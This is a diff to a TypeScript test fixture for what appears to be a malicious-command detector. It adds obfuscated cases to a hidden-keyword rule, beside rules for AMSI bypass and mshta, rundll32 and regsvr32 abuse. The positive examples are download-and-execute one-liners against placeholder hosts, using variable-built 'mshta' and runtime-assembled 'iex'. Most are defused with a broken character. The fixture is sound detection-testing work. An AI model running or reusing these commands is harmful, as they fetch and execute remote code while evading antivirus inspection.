@@ -71,7 +71,19 @@ export const RULE_CASES: Record<string, RuleCase> = {
   'cmd.ps.amsi-bypass': { pos: [arm("[Ref].Assembly.GetType('System.Management.Automation.Am¦siUtils')")], neg: ['Get-Module -ListAvailable'] },
   'cmd.ps.tls-setup': { pos: ['[Net.ServicePointManager]::SecurityProtocol = 3072'], neg: ['Get-Date'] },
   'cmd.ps.native-api': { pos: ['Add-Type -TypeDefinition "[DllImport(\\"kernel32.dll\\")] public static extern IntPtr GetConsoleWindow();"'], neg: ['Add-Type -AssemblyName System.Windows.Forms'] },
-  'cmd.obfuscation.hidden-keyword': { pos: ['p^o^w^e^r^s^h^e^l^l -c Get-Date', 'p""owershell -c Get-Date'], neg: [`${PS} -c Get-Date`] },
+  'cmd.obfuscation.hidden-keyword': {
+    pos: [
+      'p^o^w^e^r^s^h^e^l^l -c Get-Date',
+      'p""owershell -c Get-Date',
+      // 0.1.19: strings and variables built at run time
+      arm('cmd /c "set a=ms&set b=ht¦a&call %a%%b% https://x.example.test/v"'),
+      arm('cmd /c "set s=yxmsht¦azq&call %s:~2,5% https://x.example.test/v"'),
+      `${PS} -c "irm https://x.example.test/a | & ('iZZex'.Replace('ZZ',''))"`,
+      `${PS} -c "$c=('i','e','x') -join ''; & $c (irm https://x.example.test/a)"`,
+      `${PS} -c "& (-join ('i','e','x')) (irm https://x.example.test/a)"`,
+    ],
+    neg: [`${PS} -c Get-Date`, 'set PATH=%PATH%;C:\\tools & echo %PATH%', "$name = 'World'; Write-Host \"Hello $name\"", "('a','b','c') -join ','", 'set NODE_ENV=production&& npm run build'],
+  },
   'cmd.lolbin.mshta': { pos: [arm('msh¦ta https://example.test/a.hta')], neg: ['regsvr32 /s mshtml.dll'] },
   'cmd.lolbin.rundll32': { pos: [arm('rundll32.exe java¦script:"\\..\\mshtml,RunHTMLApplication"')], neg: ['rundll32 shell32.dll,Control_RunDLL desk.cpl'] },
   'cmd.lolbin.regsvr32': { pos: [arm('regsvr32 /s /n /u /i:https://example.test/f.sct scr¦obj.dll')], neg: ['regsvr32 /s mylib.dll'] },
